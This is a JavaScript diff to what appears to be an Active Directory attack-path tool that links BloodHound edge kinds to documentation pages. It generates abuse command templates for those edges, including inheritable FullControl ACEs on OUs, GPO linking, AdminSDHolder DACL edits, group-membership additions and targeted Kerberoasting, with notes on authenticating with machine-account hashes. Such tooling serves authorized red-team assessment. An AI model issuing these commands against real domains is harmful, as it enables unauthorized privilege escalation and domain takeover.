@@ -46,6 +46,68 @@ function quoteNames(text) {
   }).join("\n");
 }
 
+// BH_EDGE_SLUGS maps a KeylineAD edge kind to the slug of its page in the official BloodHound
+// Community Edition edge documentation (https://bloodhound.specterops.io/resources/edges/<slug>),
+// where SpecterOps keeps the up-to-date Linux and Windows abuse commands. Every slug below was
+// verified against the live sitemap. Kinds with no dedicated BH CE page (BadSuccessor, ESC2,
+// UnconstrainedDelegation, PasswordInFile, ReadBitLockerRecovery, HasShadowPrincipal,
+// SelfGrantDelegation, CreateChild, WriteProperty) are intentionally absent and fall back to the
+// edges overview page.
+export const BH_EDGE_SLUGS = {
+  AbuseTGTDelegation: "abuse-tgt-delegation", AddKeyCredentialLink: "add-key-credential-link",
+  AddMember: "add-member", AddSelf: "add-self", AdminTo: "admin-to", AllExtendedRights: "all-extended-rights",
+  AllowedToAct: "allowed-to-act", AllowedToDelegate: "allowed-to-delegate", CanPSRemote: "can-ps-remote",
+  CanRDP: "can-rdp", CoerceAndRelayNTLMToADCS: "coerce-and-relay-ntlm-to-adcs",
+  CoerceAndRelayNTLMToADCSRPC: "coerce-and-relay-ntlm-to-adcs-rpc", CoerceAndRelayNTLMToLDAP: "coerce-and-relay-ntlm-to-ldap",
+  CoerceAndRelayNTLMToLDAPS: "coerce-and-relay-ntlm-to-ldaps", CoerceAndRelayNTLMToSMB: "coerce-and-relay-ntlm-to-smb",
+  CoerceToTGT: "coerce-to-tgt", Contains: "contains", CrossForestTrust: "cross-forest-trust", DCSync: "dc-sync",
+  DumpSMSAPassword: "dump-smsa-password", Enroll: "enroll", ESC1: "adcs-esc1", ESC3: "adcs-esc3", ESC4: "adcs-esc4",
+  ESC6: "adcs-esc6a", ESC9: "adcs-esc9a", ESC10: "adcs-esc10a", ESC13: "adcs-esc13", ESC16: "adcs-esc16",
+  ExecuteDCOM: "execute-dcom", ForceChangePassword: "force-change-password", GenericAll: "generic-all",
+  GenericWrite: "generic-write", GetChanges: "get-changes", GetChangesAll: "get-changes-all", GoldenCert: "golden-cert",
+  GPLink: "gp-link", HasSession: "has-session", HasSIDHistory: "has-sid-history", MemberOf: "member-of",
+  Owns: "owns", OwnsLimitedRights: "owns-limited-rights", ReadGMSAPassword: "read-gmsa-password",
+  ReadLAPSPassword: "read-laps-password", SameForestTrust: "same-forest-trust", SpoofSIDHistory: "spoof-sid-history",
+  WriteAccountRestrictions: "write-account-restrictions", WriteAltSecurityIdentities: "write-alt-security-identities",
+  WriteDacl: "write-dacl", WriteGPLink: "write-gp-link", WriteOwner: "write-owner", WriteOwnerLimitedRights: "write-owner-limited-rights",
+  WriteSPN: "write-spn", ManageCA: "manage-ca", ManageCertificates: "manage-certificates", SQLAdmin: "sql-admin",
+  ESC7: "manage-ca", ESC8: "coerce-and-relay-ntlm-to-adcs", ESC11: "coerce-and-relay-ntlm-to-adcs-rpc"
+};
+
+// bloodhoundEdgeURL returns the canonical BloodHound CE documentation URL for an edge kind, or the
+// edges overview page when the kind has no dedicated page.
+export function bloodhoundEdgeURL(kind) {
+  const base = "https://bloodhound.specterops.io/resources/edges/";
+  const slug = BH_EDGE_SLUGS[kind];
+  return slug ? base + slug : base + "overview";
+}
+
+// ouControlLinux: with full control of an OU, the two real options are an inherited ACE pushed down
+// to the objects inside (dacledit -inheritance) or linking a GPO you control to the OU (gPLink).
+function ouControlLinux({ srcSam, tgtName, dom, dc }) {
+  const ou = stripDomain(tgtName);
+  return `# Option A: push a full-control ACE down to every object in the OU\n` +
+    `dacledit.py -action write -rights FullControl -inheritance -principal '${srcSam}' -target-dn '<DN of ${ou}>' '${dom}/${srcSam}:<pass>' -dc-ip ${dc}\n` +
+    `# Option B: link a GPO you control to the OU (works even where inheritance is blocked)\n` +
+    `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add gplink '<DN of ${ou}>' '<your GPO GUID>'`;
+}
+function ouControlWindows({ tgtName }) {
+  return `# Link a GPO you control, or add an inheritable ACE, to the OU\nNew-GPLink -Name '<your GPO>' -Target '<DN of ${stripDomain(tgtName)}>'`;
+}
+// containerControlLinux: control of a container (e.g. AdminSDHolder) is abused by editing its DACL;
+// for AdminSDHolder the change propagates to protected groups on the next SDProp run.
+function containerControlLinux({ srcSam, tgtName, dom, dc }) {
+  return `# Edit the container's DACL (AdminSDHolder changes propagate to protected groups ~60 min later)\n` +
+    `dacledit.py -action write -rights FullControl -principal '${srcSam}' -target-dn '<DN of ${stripDomain(tgtName)}>' '${dom}/${srcSam}:<pass>' -dc-ip ${dc}`;
+}
+// aclTargetOverride returns the right command set when an ACL edge points at an OU or container,
+// instead of the account-only default (shadow credentials, kerberoast) that does not apply there.
+function aclTargetOverride(ctx, win) {
+  if (ctx.tgtKind === "OU") return win ? ouControlWindows(ctx) : ouControlLinux(ctx);
+  if (ctx.tgtKind === "Container") return win ? `# Edit the container DACL via PowerView\nAdd-DomainObjectAcl -TargetIdentity '<DN of ${stripDomain(ctx.tgtName)}>' -PrincipalIdentity '${ctx.srcSam}' -Rights All` : containerControlLinux(ctx);
+  return null;
+}
+
 export const EDGE_INTEL = {
   GetChanges: {
     category: "ACL Abuse",
@@ -270,8 +332,11 @@ export const EDGE_INTEL = {
     category: "ACL Abuse",
     mitre: "T1098 / T1222 (Account & DACL Manipulation)",
     summary: "Full control over the target object. Exact exploitation depends on target object type (Group: AddMember, User: Shadow Credentials / Targeted Kerberoast / Password Reset, Computer: RBCD, GPO: Task Injection, CertTemplate: ESC4, Domain: DCSync).",
-    linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
+    linuxAbuse: (ctx) => {
+      const { srcSam, tgtName, tgtKind, dom, dc } = ctx;
       const tgtClean = stripDomain(tgtName);
+      const ov = aclTargetOverride(ctx, false);
+      if (ov) return ov;
       if (tgtKind === "Group") {
         return `# Add controlled account to target group\nbloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add groupMember '${tgtClean}' '${srcSam}'`;
       }
@@ -299,8 +364,11 @@ export const EDGE_INTEL = {
         `# Option B: Targeted Kerberoasting\n` +
         `targetedKerberoast.py -d ${dom} -u '${srcSam}' -p '<pass>' --dc-ip ${dc} --target-user '${tgtClean}'`;
     },
-    windowsAbuse: ({ srcSam, tgtName, tgtKind }) => {
+    windowsAbuse: (ctx) => {
+      const { srcSam, tgtName, tgtKind } = ctx;
       const tgtClean = stripDomain(tgtName);
+      const ov = aclTargetOverride(ctx, true);
+      if (ov) return ov;
       if (tgtKind === "Group") {
         return `Add-DomainGroupMember -Identity '${tgtClean}' -Members '${srcSam}'`;
       }
@@ -321,8 +389,11 @@ export const EDGE_INTEL = {
     category: "ACL Abuse",
     mitre: "T1222.001 (Windows File & Directory / AD Permissions Modification)",
     summary: "Allows modifying the target object's DACL to grant GenericAll, DCSync, AddMember, or Enrollment permissions to an attacker-controlled account.",
-    linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
+    linuxAbuse: (ctx) => {
+      const { srcSam, tgtName, tgtKind, dom, dc } = ctx;
       const tgtClean = stripDomain(tgtName);
+      const ov = aclTargetOverride(ctx, false);
+      if (ov) return `# Step 1: Grant yourself control of the DACL\nbloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${tgtClean}' '${srcSam}'\n# Step 2: Abuse that control\n${ov}`;
       const followUp = tgtKind === "Group"
         ? `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add groupMember '${tgtClean}' '${srcSam}'`
         : (tgtKind === "Domain"
@@ -1078,10 +1149,24 @@ export function getEdgeIntel({
   const dc = dcHost && dcHost !== "<dc_ip>" ? markName(commandSafe(dcHost)).toLowerCase() : "<dc_ip>";
   const safeSrc = commandSafe(srcName);
   const safeTgt = commandSafe(tgtName);
-  const srcSam = samFromPrincipal(markName(safeSrc), "user");
+  // The account you authenticate as. A group cannot log in, so show a placeholder for a member you
+  // control; a computer logs in as its machine account (NAME$), usually with its hash.
+  const rawSam = samFromPrincipal(markName(safeSrc), "user");
+  let srcSam = rawSam;
+  let idNote = "";
+  if (srcKind === "Group") {
+    srcSam = `<a member of ${rawSam}>`;
+    idNote = `# ${stripDomain(srcName)} is a group. Run these as any account you control that is a member of it, and put that account where you see <a member of ${stripDomain(srcName)}>.\n`;
+  } else if (srcKind === "Computer") {
+    srcSam = computerSam(safeSrc);
+    idNote = `# ${srcSam} is a computer account. Authenticate with its hash (-H <nt>) or AES key, not a password; swap -p '<pass>' for -H '<nt>' below.\n`;
+  }
+  if (!["User", "Group", "Computer", "GMSA"].includes(srcKind)) {
+    idNote = `# ${stripDomain(srcName)} is not an account, so nothing can log in as it. Where a command uses it as the user name, put an account of your own.\n`;
+  }
   const ctx = { kind, srcName: markName(safeSrc), srcSam, srcKind, tgtName: markName(safeTgt), tgtKind, dom, dc };
   const renamed = safeSrc !== String(srcName || "") || safeTgt !== String(tgtName || "");
-  const warn = renamed ? "# Characters a shell would run were replaced with _ in the names below: check the real names first.\n" : "";
+  const warn = (renamed ? "# Characters a shell would run were replaced with _ in the names below: check the real names first.\n" : "") + idNote;
 
   const base = EDGE_INTEL[kind] || {
     category: "Attack Relationship",
@@ -1096,19 +1181,28 @@ export function getEdgeIntel({
 
   let linuxCmd = typeof base.linuxAbuse === "function" ? base.linuxAbuse(ctx) : base.linuxAbuse;
   if (linuxCmd !== poc) linuxCmd = quoteNames(linuxCmd);
+  const linuxSteps = linuxCmd;
   if (poc && EDGE_INTEL[kind]) {
     linuxCmd += `\n\n# Scan PoC note:\n# ${poc.replace(/\n/g, "\n# ")}`;
   }
 
+  const windowsSteps = quoteNames(typeof base.windowsAbuse === "function" ? base.windowsAbuse(ctx) : base.windowsAbuse);
+
   return {
     category: base.category,
     mitre: base.mitre,
+    // The commands alone, and the notes about them, for a panel that shows one step at a time.
+    linuxSteps,
+    windowsSteps,
+    notes: warn.split("\n").filter(Boolean).map((l) => l.replace(/^#\s*/, "")),
     summary: proof ? `${base.summary}\n\nEvidence: ${proof}` : base.summary,
     baseSummary: base.summary,
     linuxAbuse: warn + linuxCmd,
-    windowsAbuse: warn + quoteNames(typeof base.windowsAbuse === "function" ? base.windowsAbuse(ctx) : base.windowsAbuse),
+    windowsAbuse: warn + windowsSteps,
     opsec: base.opsec,
     remediation: remediation || base.remediation,
-    references: base.references || []
+    references: base.references || [],
+    bhEdgeURL: bloodhoundEdgeURL(kind),
+    bhEdgeHasPage: Boolean(BH_EDGE_SLUGS[kind])
   };
 }
